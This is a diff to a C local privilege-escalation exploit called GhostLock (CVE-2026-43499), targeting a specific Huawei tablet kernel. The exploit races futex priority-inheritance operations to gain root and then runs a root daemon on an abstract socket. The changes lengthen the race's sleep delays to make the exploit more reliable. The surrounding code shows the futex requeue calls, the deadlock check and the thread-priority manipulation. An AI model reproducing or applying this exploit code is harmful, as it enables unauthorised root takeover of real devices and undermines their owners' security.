@@ -1,7 +1,8 @@
 /* ghostd.c — GhostLock (CVE-2026-43499) two-write root + daemon
  * Target: Huawei BTK-W09, kernel 5.10.136-gee92b77a949c-dirty
  * Patches applied: sample_syscall 4th arg, capget v3 buffer,
- * setfsuid/setfsgid, re-exec as root daemon on abstract socket "@ghostd".
+ * setfsuid/setfsgid, re-exec as root daemon on abstract socket "@ghostd",
+ * increased futex PI settle delays for Shizuku/scheduler stability.
  */
 #define _GNU_SOURCE
 #include <stdio.h>
@@ -305,7 +306,7 @@ static void *waiter_fn(void *a){ (void)a; pid_t t=(pid_t)syscall(SYS_gettid); w_
     __atomic_store_n(&cycle_futex,(uint32_t)t,__ATOMIC_RELEASE);
     __atomic_store_n(&w_ready,1,__ATOMIC_RELEASE);
     while(!__atomic_load_n(&o_blocking,__ATOMIC_ACQUIRE)) sched_yield();
-    usleep(20000);
+    usleep(60000);
     __atomic_store_n(&w_waiting,1,__ATOMIC_RELEASE);
     struct timespec ts; clock_gettime(CLOCK_MONOTONIC,&ts);
     ts.tv_nsec+=500000000; if(ts.tv_nsec>=1000000000){ts.tv_sec++;ts.tv_nsec-=1000000000;}
@@ -391,7 +392,7 @@ int main(int argc, char **argv){
     pthread_create(&w,NULL,waiter_fn,NULL);
     pthread_create(&h,NULL,helper_fn,NULL);
     while(!__atomic_load_n(&w_waiting,__ATOMIC_ACQUIRE)) sched_yield();
-    usleep(40000); setpriority(PRIO_PROCESS,w_tid,15);
+    usleep(150000); setpriority(PRIO_PROCESS,w_tid,15);
 
     long ret=xfutex(&futex1,FCRQ,1,(void*)(uintptr_t)1,&futex2,0);
     if(ret!=-1||errno!=EDEADLK){pr("[!] no EDEADLK\n");return 1;}
